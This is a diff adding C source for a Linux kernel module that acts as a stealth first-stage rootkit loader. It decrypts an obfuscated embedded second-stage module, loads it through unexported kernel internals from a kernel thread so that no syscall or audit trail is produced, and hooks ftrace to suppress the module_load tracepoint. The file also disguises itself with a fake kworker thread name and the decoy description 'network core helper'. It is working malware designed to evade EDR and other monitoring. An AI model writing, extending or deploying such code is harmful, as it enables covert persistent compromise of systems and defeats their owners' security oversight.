@@ -1,0 +1,372 @@
+/* seed/chain_seed.c — first-stage LKM that loads the real module from an
+ * anonymous shmem file in kernel context.
+ *
+ * Loaded from the initrd before userland EDR agents exist.  The stage-2
+ * module bytes are embedded XOR-obfuscated in .rodata (the initrd copy of
+ * this module is itself ChaCha20-encrypted by the existing stager).  A
+ * kthread reconstructs stage-2, writes it to a shmem file, and calls the
+ * kernel's static module loader directly — no fd table entry, no path, no
+ * memfd, no finit_module/init_module syscall from userland, and no audit
+ * context (kthread).  An ftrace hook on __traceiter_module_load suppresses
+ * the module_load tracepoint for the stage-2 name only; the hook is removed
+ * as soon as the load returns and stage-2 hides both modules.
+ */
+#include <linux/module.h>
+#include <linux/kernel.h>
+#include <linux/version.h>
+#include <linux/init.h>
+#include <linux/kthread.h>
+#include <linux/delay.h>
+#include <linux/vmalloc.h>
+#include <linux/slab.h>
+#include <linux/fs.h>
+#include <linux/file.h>
+#include <linux/shmem_fs.h>
+#include <linux/mm.h>
+#include <linux/elf.h>
+#include <linux/kallsyms.h>
+#include <linux/kprobes.h>
+#include <linux/ftrace.h>
+#include <linux/uaccess.h>
+#include <linux/string.h>
+#include <linux/err.h>
+#include <linux/atomic.h>
+#include <linux/sched.h>
+#include <linux/dynamic_debug.h>
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,10,0)
+#include <linux/kernel_read_file.h>
+#endif
+#include "../ftrace/ftrace_helper.h"
+
+#ifndef NCH_STAGE2_NAME
+#define NCH_STAGE2_NAME "net_core_helper"
+#endif
+
+/* Read by the stage-2 hider (modules/hide_module.c) via kallsyms. */
+struct module *nch_seed_module_self;
+
+extern const unsigned char seed_blob_data[];
+extern const unsigned char seed_blob_data_end[];
+#include "seed_blob_key.h"
+
+/* Exact layout of the target kernel's struct load_info.  Only the fields
+ * before .hdr/.len matter to the loader, but the full struct is reproduced
+ * so the static load_module() sees a correctly sized/zeroed object. */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6,8,0)
+struct nch_load_info {
+	const char *name;
+	struct module *mod;
+	Elf_Ehdr *hdr;
+	unsigned long len;
+	Elf_Shdr *sechdrs;
+	char *secstrings, *strtab;
+	unsigned long symoffs, stroffs, init_typeoffs, core_typeoffs;
+	bool sig_ok;
+#ifdef CONFIG_KALLSYMS
+	unsigned long mod_kallsyms_init_off;
+#endif
+#ifdef CONFIG_MODULE_DECOMPRESS
+#ifdef CONFIG_MODULE_STATS
+	unsigned long compressed_len;
+#endif
+	struct page **pages;
+	unsigned int max_pages;
+	unsigned int used_pages;
+#endif
+	struct {
+		unsigned int sym, str, mod, vers, info, pcpu;
+	} index;
+};
+#elif LINUX_VERSION_CODE >= KERNEL_VERSION(6,1,0)
+struct nch_load_info {
+	const char *name;
+	struct module *mod;
+	Elf_Ehdr *hdr;
+	unsigned long len;
+	Elf_Shdr *sechdrs;
+	char *secstrings, *strtab;
+	unsigned long symoffs, stroffs, init_typeoffs, core_typeoffs;
+	struct _ddebug_info dyndbg;
+	bool sig_ok;
+#ifdef CONFIG_KALLSYMS
+	unsigned long mod_kallsyms_init_off;
+#endif
+#ifdef CONFIG_MODULE_DECOMPRESS
+	struct page **pages;
+	unsigned int max_pages;
+	unsigned int used_pages;
+#endif
+	struct {
+		unsigned int sym, str, mod, vers, info, pcpu;
+	} index;
+};
+#else
+struct nch_load_info {
+	const char *name;
+	struct module *mod;
+	Elf_Ehdr *hdr;
+	unsigned long len;
+	Elf_Shdr *sechdrs;
+	char *secstrings, *strtab;
+	unsigned long symoffs, stroffs, init_typeoffs, core_typeoffs;
+	struct _ddebug *debug;
+	unsigned int num_debug;
+	bool sig_ok;
+#ifdef CONFIG_KALLSYMS
+	unsigned long mod_kallsyms_init_off;
+#endif
+	struct {
+		unsigned int sym, str, mod, vers, info, pcpu;
+	} index;
+};
+#endif
+
+static unsigned int chain_delay_ms;
+module_param(chain_delay_ms, uint, 0444);
+MODULE_PARM_DESC(chain_delay_ms, "delay before loading the embedded module");
+
+typedef unsigned long (*seed_kln_t)(const char *name);
+static seed_kln_t seed_kln;
+
+static unsigned long seed_resolve_sym(const char *name)
+{
+	if (!seed_kln) {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,7,0)
+		struct kprobe kp = { .symbol_name = "kallsyms_lookup_name" };
+
+		if (register_kprobe(&kp) == 0) {
+			seed_kln = (seed_kln_t)kp.addr;
+			unregister_kprobe(&kp);
+		}
+#else
+		seed_kln = (seed_kln_t)kallsyms_lookup_name;
+#endif
+	}
+	return seed_kln ? seed_kln(name) : 0;
+}
+
+/* ---- module_load tracepoint suppression for stage-2 only ---- */
+static bool seed_loading;
+static unsigned long seed_tp_addr;
+static struct ftrace_ops seed_tp_ops;
+static bool seed_tp_installed;
+
+static notrace int seed_skip_ret(void *data, struct module *mod)
+{
+	return 0;
+}
+
+static notrace void seed_tp_cb(unsigned long ip, unsigned long parent_ip,
+			       struct ftrace_ops *ops,
+			       struct ftrace_regs *fregs)
+{
+	struct pt_regs *regs;
+	struct module *mod;
+
+	if (!READ_ONCE(seed_loading))
+		return;
+	regs = ftrace_get_regs(fregs);
+	if (!regs)
+		return;
+	/* __traceiter_module_load(void *__data, struct module *mod) */
+	mod = (struct module *)regs->si;
+	if (!mod)
+		return;
+	if (strncmp(mod->name, NCH_STAGE2_NAME, sizeof(mod->name)) == 0)
+		nch_set_ip(fregs, (unsigned long)seed_skip_ret);
+}
+
+static int seed_hook_install(void)
+{
+	unsigned long addr, rec;
+	int err;
+
+	addr = seed_resolve_sym("__traceiter_module_load");
+	if (!addr)
+		return -ENOENT;
+
+	seed_tp_ops.func = seed_tp_cb;
+	seed_tp_ops.flags = FTRACE_OPS_FL_SAVE_REGS |
+			    FTRACE_OPS_FL_RECURSION |
+			    FTRACE_OPS_FL_IPMODIFY;
+	err = ftrace_set_filter_ip(&seed_tp_ops, addr, 0, 0);
+	if (err) {
+		unsigned long (*fl)(unsigned long);
+
+		fl = (unsigned long (*)(unsigned long))
+			seed_resolve_sym("ftrace_location");
+		rec = fl ? fl(addr) : 0;
+		if (rec)
+			err = ftrace_set_filter_ip(&seed_tp_ops, rec, 0, 0);
+	}
+	if (err)
+		return err;
+	err = register_ftrace_function(&seed_tp_ops);
+	if (err) {
+		ftrace_set_filter_ip(&seed_tp_ops, addr, 1, 0);
+		return err;
+	}
+	seed_tp_addr = addr;
+	seed_tp_installed = true;
+	return 0;
+}
+
+static void seed_hook_remove(void)
+{
+	if (!seed_tp_installed)
+		return;
+	unregister_ftrace_function(&seed_tp_ops);
+	ftrace_set_filter_ip(&seed_tp_ops, seed_tp_addr, 1, 0);
+	seed_tp_installed = false;
+}
+
+/* ---- stage-2 loader ---- */
+static int seed_load_via_load_module(struct file *f)
+{
+	typedef int (*nch_load_module_t)(struct nch_load_info *,
+					 const char __user *, int);
+	nch_load_module_t fn;
+	struct nch_load_info info;
+	void *hdr = NULL;
+	long rlen;
+	int ret;
+
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,10,0)
+	{
+		loff_t rsz = 0;
+
+		ret = kernel_read_file(f, &hdr, &rsz, INT_MAX,
+				       READING_MODULE);
+		rlen = (ret == 0) ? (long)rsz : (long)ret;
+	}
+#else
+	rlen = kernel_read_file(f, 0, &hdr, INT_MAX, NULL,
+				READING_MODULE);
+	ret = (rlen < 0) ? (int)rlen : 0;
+#endif
+	if (ret)
+		return ret;
+
+	fn = (nch_load_module_t)seed_resolve_sym("load_module");
+	if (!fn) {
+		vfree(hdr);
+		return -ENOENT;
+	}
+	memset(&info, 0, sizeof(info));
+	info.hdr = (Elf_Ehdr *)hdr;
+	info.len = (unsigned long)rlen;
+	return fn(&info, NULL, 0);
+}
+
+static int seed_load_stage2(void)
+{
+	size_t len = (size_t)(seed_blob_data_end - seed_blob_data);
+	unsigned char key[32];
+	unsigned char *buf;
+	struct file *f;
+	loff_t pos = 0;
+	size_t off = 0;
+	int i, ret;
+
+	if (!len)
+		return -EINVAL;
+	for (i = 0; i < 32; i++)
+		key[i] = seed_blob_key_a[i] ^ seed_blob_key_b[i];
+
+	buf = vmalloc(len);
+	if (!buf) {
+		memzero_explicit(key, sizeof(key));
+		return -ENOMEM;
+	}
+	for (off = 0; off < len; off++)
+		buf[off] = seed_blob_data[off] ^ key[off & 31];
+	memzero_explicit(key, sizeof(key));
+
+	f = shmem_file_setup("cfg", (loff_t)len, VM_NORESERVE);
+	if (IS_ERR(f)) {
+		ret = PTR_ERR(f);
+		vfree(buf);
+		return ret;
+	}
+
+	off = 0;
+	while (off < len) {
+		ssize_t w = kernel_write(f, buf + off, len - off, &pos);
+
+		if (w <= 0) {
+			ret = w ? (int)w : -EIO;
+			goto out;
+		}
+		off += (size_t)w;
+	}
+	vfree(buf);
+	buf = NULL;
+
+	WRITE_ONCE(seed_loading, true);
+	smp_wmb();
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6,8,0)
+	{
+		typedef int (*nch_init_file_t)(struct file *,
+					       const char __user *, int);
+		nch_init_file_t fn = (nch_init_file_t)
+			seed_resolve_sym("init_module_from_file");
+
+		if (fn)
+			ret = fn(f, NULL, 0);
+		else
+			ret = seed_load_via_load_module(f);
+	}
+#else
+	ret = seed_load_via_load_module(f);
+#endif
+	WRITE_ONCE(seed_loading, false);
+	smp_wmb();
+
+out:
+	if (buf)
+		vfree(buf);
+	fput(f);
+	return ret;
+}
+
+static int seed_thread_fn(void *arg)
+{
+	int ret;
+
+	if (READ_ONCE(chain_delay_ms))
+		msleep(READ_ONCE(chain_delay_ms));
+	ret = seed_load_stage2();
+	seed_hook_remove();
+	pr_debug("seed: chainload ret=%d\n", ret);
+	return 0;
+}
+
+static struct task_struct *seed_thread;
+
+static int __init seed_init(void)
+{
+	int ret;
+
+	nch_seed_module_self = THIS_MODULE;
+	ret = seed_hook_install();
+	if (ret)
+		return ret;
+	seed_thread = kthread_run(seed_thread_fn, NULL, "kworker/u16:2");
+	if (IS_ERR(seed_thread)) {
+		ret = PTR_ERR(seed_thread);
+		seed_thread = NULL;
+		seed_hook_remove();
+		return ret;
+	}
+	return 0;
+}
+
+static void __exit seed_exit(void)
+{
+	seed_hook_remove();
+}
+
+module_init(seed_init);
+module_exit(seed_exit);
+MODULE_LICENSE("GPL");
+MODULE_DESCRIPTION("network core helper");
